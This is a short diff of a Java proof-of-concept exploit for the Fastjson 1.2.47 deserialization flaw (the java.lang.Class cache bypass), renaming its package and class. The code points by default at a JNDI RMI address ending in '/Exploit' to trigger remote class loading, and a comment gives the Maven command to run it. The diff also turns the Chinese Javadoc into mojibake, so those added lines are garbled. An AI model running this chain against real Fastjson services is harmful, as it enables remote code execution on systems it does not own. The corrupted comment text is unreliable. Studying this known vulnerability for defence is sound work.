@@ -1,14 +1,14 @@
-package com.nk7.demo;
+package com.nk7.v1247;
 
 import com.alibaba.fastjson.JSON;
 import com.alibaba.fastjson.parser.Feature;
 
 /**
- * 博客「1.2.47 java.lang.Class + val 缓存」链，默认可不开启 AutoType。
+ * 鍗氬銆?.2.47 java.lang.Class + val 缂撳瓨銆嶉摼锛岄粯璁ゅ彲涓嶅紑鍚?AutoType銆?
  * <p>
- * 使用：mvn -q exec:java -Dexec.mainClass=com.wuya.demo.Poc147 -Pfv-147
+ * 浣跨敤锛歮vn -q exec:java -Dexec.mainClass=com.wuya.demo.Poc147 -Pfv-147
  */
-public class Poc147 {
+public class Fastjson1247ReflectionPoc {
 
     public static void main(String[] args) {
         String rmi = args.length > 0 ? args[0] : "rmi://127.0.0.1:1099/Exploit";
@@ -28,3 +28,4 @@ public class Poc147 {
         System.out.println("done, root type: " + (obj != null ? obj.getClass().getName() : "null"));
     }
 }
+
